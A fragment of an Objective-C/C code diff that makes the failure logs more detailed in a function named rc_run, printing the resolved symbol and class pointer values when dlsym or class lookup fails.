           difftimeFn, atofFn);
     if (!g_rcMsgSend || !mallocFn || !memsetFn || !setjmpFn || !difftimeFn ||
         !atofFn) {
+        NSLog(@"[rc] demo: FAIL dlsym msgSend=%#llx malloc=%#llx memset=%#llx "
+              "setjmp=%#llx difftime=%#llx atof=%#llx", g_rcMsgSend, mallocFn,
+              memsetFn, setjmpFn, difftimeFn, atofFn);
         return -1;
     }
 
@@ -2188,7 +2395,10 @@ int rc_run(void (^progress)(NSInteger stage))
     uint64_t timingCls = rc_nsclass("CAMediaTimingFunction");
     if (!appCls || !winCls || !imgCls || !ivCls || !strCls || !numCls ||
         !animCls) {
-        NSLog(@"[rc] demo: class resolution failed");
+        NSLog(@"[rc] demo: FAIL class resolution app=%#llx win=%#llx img=%#llx "
+              "iv=%#llx cfg=%#llx str=%#llx num=%#llx anim=%#llx timing=%#llx",
+              appCls, winCls, imgCls, ivCls, cfgCls, strCls, numCls, animCls,
+              timingCls);
         return -1;
     }
 
